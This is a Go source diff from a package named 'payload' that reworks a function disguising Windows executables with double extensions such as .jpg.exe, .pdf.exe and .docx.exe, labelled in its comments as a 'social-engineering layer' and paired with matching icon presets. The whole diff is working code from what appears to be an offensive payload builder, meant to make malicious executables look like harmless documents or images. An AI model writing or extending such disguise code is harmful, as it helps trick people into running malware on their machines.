@@ -1,6 +1,9 @@
 package payload
 
-import "strings"
+import (
+	"path/filepath"
+	"strings"
+)
 
 // ── EXE disguise (social-engineering layer) ────────────────────────────────
 // Three places used to hardcode the disguise→extension mapping independently
@@ -62,25 +65,42 @@ func DisguiseExtFor(disguise string) string {
 // applying the new one, so re-generating never stacks photo.jpg.pdf.exe.
 var allDisguiseExts = []string{".jpg", ".jpeg", ".pdf", ".docx", ".doc", ".xlsx", ".xls", ".zip", ".txt", ".png"}
 
+func hasSuffixFold(s, suffix string) bool {
+	return len(s) >= len(suffix) && strings.EqualFold(s[len(s)-len(suffix):], suffix)
+}
+
 // ApplyDisguiseFilename rewrites name to the disguised double-extension form
-// (base + ext + .exe). Names without a disguise ext only gain .exe.
+// (base + ext + .exe). A name that already carries the requested lookalike
+// extension only gains .exe; switching to another disguise replaces the old
+// lookalike suffix instead of stacking it. With no disguise the operator's own
+// extension is never rewritten: only a bare name (or one ending in .exe)
+// produces an executable-looking file.
 func ApplyDisguiseFilename(name, disguise string) string {
 	ext := DisguiseExtFor(disguise)
-	base := strings.TrimSuffix(name, ".exe")
-	base = strings.TrimSuffix(base, ".EXE")
+	base := name
+	hadExe := hasSuffixFold(base, ".exe")
+	if hadExe {
+		base = base[:len(base)-len(".exe")]
+	}
+	if ext == "" {
+		if hadExe {
+			return name
+		}
+		if filepath.Ext(base) != "" {
+			return name
+		}
+		return name + ".exe"
+	}
+	if hasSuffixFold(base, ext) {
+		return base + ".exe"
+	}
 	for _, e := range allDisguiseExts {
-		if strings.HasSuffix(strings.ToLower(base), e) {
+		if len(base) > len(e) && hasSuffixFold(base, e) {
 			base = base[:len(base)-len(e)]
 			break
 		}
 	}
-	if ext != "" && !strings.Contains(strings.ToLower(name), ext) {
-		return base + ext + ".exe"
-	}
-	if strings.HasSuffix(strings.ToLower(name), ".exe") {
-		return name
-	}
-	return base + ".exe"
+	return base + ext + ".exe"
 }
 
 // DisguiseIconPreset maps a disguise to the embedded icon preset to use when
